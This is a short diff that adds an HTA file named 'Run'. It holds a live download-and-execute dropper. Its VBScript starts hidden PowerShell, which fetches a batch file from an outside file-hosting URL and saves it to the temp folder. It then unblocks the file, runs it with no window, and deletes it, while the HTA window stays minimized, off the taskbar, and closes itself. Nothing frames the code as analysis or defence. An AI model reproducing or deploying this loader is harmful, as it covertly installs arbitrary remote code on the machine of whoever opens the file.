@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Run</title>
+<HTA:APPLICATION ID="o" WINDOWSTATE="minimize" BORDER="none" SHOWINTASKBAR="no" />
+<script language="VBScript">
+    ' This runs your working PowerShell command – hidden, no console, no prompts
+    CreateObject("WScript.Shell").Run "powershell -WindowStyle Hidden -c ""$u='https://pixeldrain.com/api/file/A5qavcRX';$f=Join-Path $env:TEMP 'tmp.bat';(New-Object Net.WebClient).DownloadFile($u,$f);Unblock-File $f;Start-Process -WindowStyle Hidden -FilePath $f -Wait;Remove-Item $f""", 0, False
+    window.close
+</script>
+</head>
+<body></body>
+</html>
